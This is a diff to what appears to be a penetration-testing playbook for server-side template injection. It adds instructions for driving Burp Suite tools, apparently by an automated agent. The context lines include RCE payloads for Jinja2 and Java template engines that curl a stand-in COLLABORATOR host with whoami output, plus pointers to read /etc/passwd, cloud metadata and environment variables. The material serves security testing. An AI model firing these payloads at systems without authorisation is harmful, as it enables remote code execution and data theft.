@@ -242,6 +242,8 @@ smarty
    - If `${7*7}` returns `49` → Freemarker or Velocity
    - Disambiguate Jinja2 vs Twig: `{{7*'7'}}` → Jinja2 returns `7777777` (string multiplication), Twig returns `49` (type coercion)
 
+   **Burp wiring:** Fire each probe via `burp_send_http1_request(content, targetHostname, targetPort, usesHttps)` and inspect the response body for computed expressions (`49`, `7777777`). Save confirmed engine fingerprints with `burp_create_repeater_tab(content, targetHostname, targetPort, usesHttps, tabName="ssti-<engine>")`.
+
 3. **Fingerprint the engine via error messages**
    - Send malformed payloads: `{{`, `{{7*'seven'}}`, `${7*'seven'}`
    - Parse error messages for engine name: `TemplateSyntaxError`, `Twig_Error_Syntax`, `FreemarkerTemplateException`
@@ -273,6 +275,8 @@ smarty
    - If output isn't reflected, use out-of-band callbacks: `{{config.__class__.__init__.__globals__['os'].popen('curl http://COLLABORATOR/$(whoami)')}}`
    - For Java engines: `${T(java.lang.Runtime).getRuntime().exec("curl http://COLLABORATOR/$(whoami)")}`
    - Monitor OOB listener for DNS/HTTP callbacks
+
+   **Burp wiring:** Call `burp_generate_collaborator_payload()` → embed the Collaborator domain in your SSTI-to-RCE payload → send via `burp_send_http1_request()` → poll `burp_get_collaborator_interactions(payloadId)` at 15s, 60s, 5min for DNS/HTTP callbacks confirming server-side execution.
 
 8. **Chain into impact**
    - RCE → read `/etc/passwd`, cloud metadata, env vars
